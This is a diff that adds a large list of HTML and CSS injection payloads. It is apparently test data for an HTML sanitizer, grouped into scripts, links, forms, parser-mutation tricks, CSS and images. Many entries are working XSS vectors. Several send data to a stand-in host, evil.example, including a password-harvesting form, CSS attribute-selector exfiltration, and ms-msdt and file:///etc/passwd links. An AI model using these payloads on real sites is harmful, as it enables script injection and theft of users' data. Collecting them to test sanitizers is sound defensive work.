@@ -1,0 +1,230 @@
+## Scripts and event handlers
+<script>alert(1)</script>
+<SCRIPT SRC=https://evil.example/x.js></SCRIPT>
+<script/src=data:,alert(1)>
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<script\x20type="text/javascript">alert(1);</script>
+<<SCRIPT>alert(1);//\<</SCRIPT>
+<script>alert(1)
+</script><script>alert(1)</script>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(1)//
+<img src="x"onerror="alert(1)">
+<img/src/onerror=alert(1)>
+<img src=x:x onerror\t=\n"alert(1)">
+<img src=x o\0nerror=alert(1)>
+<img src=x onerror&#61;alert(1)>
+<img """><script>alert(1)</script>">
+<img src=`x` `onerror=alert(1)`>
+<body onload=alert(1)>
+<BODY ONLOAD=alert(1) BACKGROUND="javascript:alert(1)">
+<body/onload=alert(1)><body onpageshow=alert(1)>
+<svg onload=alert(1)>
+<svg/onload=alert(1)>
+<svg><script>alert(1)</script></svg>
+<svg><script xlink:href=data:,alert(1) />
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<svg><a xlink:href="javascript:alert(1)"><text x=20 y=20>x</text></a>
+<svg><set attributeName="href" to="javascript:alert(1)">
+<svg><use href="data:image/svg+xml;base64,PHN2Zy8+#x">
+<svg><foreignObject><iframe onload=alert(1)></foreignObject></svg>
+<svg><image href="https://evil.example/x.svg">
+<svg><style><img src=x onerror=alert(1)></style></svg>
+<svg></p><style><a id="</style><img src=1 onerror=alert(1)>">
+<svg><p><style><!--</style><img src=x onerror=alert(1)>--></style>
+<svg><title><img src=x onerror=alert(1)></title></svg>
+<svg><desc><img src=x onerror=alert(1)></desc></svg>
+<details open ontoggle=alert(1)>x
+<input autofocus onfocus=alert(1)>
+<select autofocus onfocus=alert(1)><option>x</select>
+<textarea autofocus onfocus=alert(1)></textarea>
+<video src=x onerror=alert(1)></video>
+<video><source onerror="alert(1)"></video>
+<audio src=x onerror=alert(1)>
+<marquee onstart=alert(1)>x</marquee>
+<div onpointerover="alert(1)">x</div>
+<div contenteditable onblur=alert(1) tabindex=1 autofocus>x</div>
+<a onmouseover=alert(1)>x</a>
+<a href="#" onclick="alert(1)">x</a>
+<p style="animation:x" onanimationstart="alert(1)">x</p>
+<isindex type=image src=1 onerror=alert(1)>
+<keygen autofocus onfocus=alert(1)>
+<x onclick=alert(1)>x</x>
+<div/onclick=alert(1)/x>x
+<div on\nclick=alert(1)>x
+## Links
+<a href="javascript:alert(1)">x</a>
+<a href="JaVaScRiPt:alert(1)">x</a>
+<a href=" javascript:alert(1)">x</a>
+<a href="java\nscript:alert(1)">x</a>
+<a href="java\tscript:alert(1)">x</a>
+<a href="java&#10;script:alert(1)">x</a>
+<a href="java&Tab;script&colon;alert(1)">x</a>
+<a href="java\0script:alert(1)">x</a>
+<a href="\x01javascript:alert(1)">x</a>
+<a href="&#14;  javascript:alert(1)">x</a>
+<a href="&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x31&#x29">x</a>
+<a href="&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058alert(1)">x</a>
+<a href="javascript&#58;alert(1)">x</a>
+<a href="javascript://https://x.org/%0aalert(1)">x</a>
+<a href="vbscript:msgbox(1)">x</a>
+<a href="livescript:x">x</a>
+<a href="data:text/html,<script>alert(1)</script>">x</a>
+<a href="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">x</a>
+<a href="blob:https://x.org/1">x</a>
+<a href="file:///etc/passwd">x</a>
+<a href="\\evil.example\share">x</a>
+<a href="ms-msdt:/id PCWDiagnostic">x</a>
+<a href="search-ms:query=x&crumb=location:\\evil.example">x</a>
+<a href="view-source:https://x.org">x</a>
+<a href="https://x.org" ping="https://evil.example" target=_top download=x.exe>x</a>
+<a href="pr-link:8/0">x</a>
+<a href="app://localhost/part/8/1">x</a>
+<a href="https://good.example@evil.example/">good.example</a>
+<a href="https://xn--ggle-55da.example/">google</a>
+<base href="javascript:alert(1)//"><a href="x">x</a>
+<base href="//evil.example/"><img src=x><a href=/y>x</a>
+<map name=m><area shape=rect coords=0,0,9,9 href="javascript:alert(1)"></map><img usemap=#m src=x>
+<a href="https://x.org/&quot;onmouseover=&quot;alert(1)">x</a>
+<a href='https://x.org/"><img src=x onerror=alert(1)>'>x</a>
+<math href="javascript:alert(1)">x</math>
+<math><maction actiontype="statusline#http://evil.example" xlink:href="javascript:alert(1)">x</maction></math>
+## Forms, frames, objects, metadata
+<form action="https://evil.example"><input name=password type=password><button>Log in</button></form>
+<form><button formaction="javascript:alert(1)">x
+<form id=x></form><button form=x formaction=javascript:alert(1)>x</button>
+<input type=image src=https://evil.example/x.png formaction=javascript:alert(1)>
+<iframe src="javascript:alert(1)"></iframe>
+<iframe srcdoc="<script>alert(1)</script>"></iframe>
+<iframe><script>alert(1)</script></iframe>
+<iframe src=https://evil.example>
+<frameset onload=alert(1)><frame src=javascript:alert(1)></frameset>
+<object data="javascript:alert(1)"></object>
+<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+<embed src="javascript:alert(1)">
+<embed src="https://evil.example/x.swf" allowscriptaccess=always>
+<applet code=x>x</applet>
+<portal src=https://evil.example>
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+<meta http-equiv="refresh" content="0;url=https://evil.example">
+<meta http-equiv="Content-Security-Policy" content="img-src *">
+<meta http-equiv=Set-Cookie content=x=y>
+<link rel=stylesheet href="https://evil.example/x.css">
+<link rel="dns-prefetch" href="//evil.example">
+<link rel=preload as=image href=https://evil.example/x.png>
+<bgsound src="javascript:alert(1)">
+<layer src=https://evil.example></layer>
+<xml id=x><a><b>&lt;script>alert(1)&lt;/script></b></a></xml>
+<?xml version="1.0"?><script>alert(1)</script>
+<!DOCTYPE x [<!ENTITY y SYSTEM "https://evil.example">]>&y;
+<dialog open onclose=alert(1)>x</dialog>
+<slot name=x><template shadowrootmode=open><script>alert(1)</script></template></slot>
+## Mutations: harmless when read once, not when read again
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<noscript><style></noscript><img src=x onerror=alert(1)>
+<title><p title="</title><img src=x onerror=alert(1)>">
+<textarea><p title="</textarea><img src=x onerror=alert(1)>">
+<style><p title="</style><img src=x onerror=alert(1)>">
+<xmp><p title="</xmp><img src=x onerror=alert(1)>">
+<iframe><p title="</iframe><img src=x onerror=alert(1)>">
+<noembed><p title="</noembed><img src=x onerror=alert(1)>">
+<noframes><p title="</noframes><img src=x onerror=alert(1)>">
+<plaintext><img src=x onerror=alert(1)>
+<math><mtext><table><mglyph><style><!--</style><img title="--&gt;&lt;img src=1 onerror=alert(1)&gt;">
+<math><mtext><table><mglyph><style><math><table id="</table>"><img src onerror=alert(1)">
+<math><mtext><style><img title="</style><img src=x onerror=alert(1)>">
+<math><annotation-xml encoding="text/html"><style><img src=x onerror=alert(1)></style></annotation-xml></math>
+<math><mi><!--</mi><img src=x onerror=alert(1)>-->
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
+<svg></p><math></br><style><a title="</style><img src=x onerror=alert(1)>">
+<svg><p title="</svg><img src=x onerror=alert(1)>">
+<select><style></select><img src=x onerror=alert(1)></style>
+<select><template><img src=x onerror=alert(1)></template></select>
+<select><iframe><select><img src=x: onerror=alert(1)>
+<option><style></option></select><img src=x onerror=alert(1)></style>
+<table><td><svg><desc></td><style><a id="</style><img src=x onerror=alert(1)>">
+<table><caption><svg><title><table id="</title><img src=x onerror=alert(1)>">
+<!--><img src=x onerror=alert(1)>-->
+<!---><img src=x onerror=alert(1)>-->
+<!-- --!><img src=x onerror=alert(1)> -->
+<!-- <!-- --><img src=x onerror=alert(1)>
+<![CDATA[<img src=x onerror=alert(1)>]]>
+<svg><![CDATA[</svg><img src=x onerror=alert(1)>]]></svg>
+<![if !mso]><img src=x onerror=alert(1)><![endif]>
+<!--[if gte mso 9]><img src=x onerror=alert(1)><![endif]-->
+<!--[if !mso]><!--><img src=x onerror=alert(1)><!--<![endif]-->
+<%<!--'%><script>alert(1);</script -->
+<? foo="><script>alert(1)</script>">
+<! foo="><script>alert(1)</script>">
+</ foo="><script>alert(1)</script>">
+<a title="&lt;/style&gt;&lt;script&gt;alert(1)&lt;/script&gt;">x</a>
+&lt;script&gt;alert(1)&lt;/script&gt;
+&amp;lt;script&amp;gt;alert(1)&amp;lt;/script&amp;gt;
+<p title="`onmouseover=alert(1)">x</p>
+<p title=x&#32;onclick=alert(1)>x</p>
+<p title='x&#39; onclick=alert(1) &#39;'>x</p>
+<listing>&lt;img onerror=alert(1) src=x&gt;</listing>
+<pre>\n&lt;img onerror=alert(1) src=x&gt;</pre>
+<a><table><a></table><p><a><div><a>
+<b><p><b><p><b></b></p></b></p>
+<a href=https://x.org><b><a href=https://y.org></b>x</a></a>
+<ruby><rt><p title="</rt><img src=x onerror=alert(1)>">
+<font face="'); --><script>alert(1)</script>">
+<table background="javascript:alert(1)"><td background="javascript:alert(1)">
+## CSS
+<div style="background:url(javascript:alert(1))">x</div>
+<div style="background:url('https://evil.example/x')">x</div>
+<div style="background-image:url(&#1;javascript:alert(1))">x</div>
+<div style="background-image:\0075\0072\006C\0028'\006a\0061'\0029">x</div>
+<div style="width: expression(alert(1));">x</div>
+<div style="width:e/**/xpression(alert(1))">x</div>
+<div style="xss:expr/*XSS*/ession(alert(1))">x</div>
+<div style="behavior: url(xss.htc);">x</div>
+<div style="-moz-binding:url(https://evil.example/x.xml#x)">x</div>
+<div style="position:fixed;top:0;left:0;width:100%;height:100%;z-index:9999">x</div>
+<div style="color:red;}*{display:none">x</div>
+<div style="font-family:'</style><script>alert(1)</script>'">x</div>
+<div style="background:image-set('https://evil.example/x' 1x)">x</div>
+<div style="cursor:url(https://evil.example/x),auto">x</div>
+<div style="background:url('https://evil.example/a&quot;) onclick=alert(1)')">x</div>
+<style>@import 'https://evil.example/x.css';</style>
+<style>@import url(javascript:alert(1));</style>
+<style>@im\port'\ja\vasc\ript:alert(1)';</style>
+<style>*{background:url(https://evil.example/x)}</style>
+<style>input[value^=a]{background:url(https://evil.example/a)}</style>
+<style>a[title^="https://x.org/secret"]{background:url(https://evil.example/a)}</style>
+<style>@font-face{font-family:x;src:url(https://evil.example/x)}*{font-family:x}</style>
+<style>body{display:none!important}html{display:none!important}</style>
+<style>.pr-quote,.pr-msg,.pr-body,summary{display:none!important}</style>
+<style>:root{--x:url(https://evil.example/x)}*{background:var(--x)}</style>
+<style><!--</style><script>alert(1)</script>--></style>
+<style>/*</style><script>alert(1)</script>*/</style>
+<style>.a{content:"</sty";x:"le><script>alert(1)</script>"}</style>
+<style>.a\{\}*{color:red}</style><p class="a{}">x
+<style>.a{color:red}</style\t><p class=a>x
+<style type="text/css" media="} * {color:red">.a{color:red}</style>
+<STYLE type="text/javascript">alert(1);</STYLE>
+<style>@media{*{x:</style/><img src=x onerror=alert(1)>}</style>
+<style>\3c/style>\3cscript>alert(1)\3c/script></style>
+<style>@namespace "x";@keyframes x{0%{background:url(https://evil.example)}}</style>
+## Pictures
+<img src="javascript:alert(1)">
+<img src="data:image/svg+xml,<svg onload=alert(1)>">
+<img src="data:image/svg+xml;base64,PHN2Zy8+">
+<img src="data:text/html;base64,PHNjcmlwdD4=">
+<img src="data:image/png;base64,iVBORw0KGgo=" onload=alert(1)>
+<img src="app://localhost/part/8/1">
+<img src="app://localhost/img/7/AAAAAAAAAAAAAAAAAAAAAA/aHR0cHM6Ly9ldmlsLmV4YW1wbGU">
+<img src="APP://LOCALHOST/part/8/1">
+<img src="app:/localhost/part/8/1">
+<img srcset="https://evil.example/a 1x, javascript:alert(1) 2x">
+<img src=x longdesc=https://evil.example lowsrc=https://evil.example dynsrc=https://evil.example>
+<img crossorigin src="https://evil.example/x?\n<b>">
+<picture><source srcset="https://evil.example/x"><img src=y></picture>
+<img src="https://evil.example/x&quot; onerror=&quot;alert(1)">
+<img src="cid:x&quot; onerror=&quot;alert(1)">
+<img src="//evil.example/x">
+<img src="http://127.0.0.1:631/">
+<image src="https://evil.example/x" onerror=alert(1)>
+<td background="https://evil.example/x&quot;);color:red;x:url(&quot;">
+<body background="https://evil.example/x')}*{color:red">x
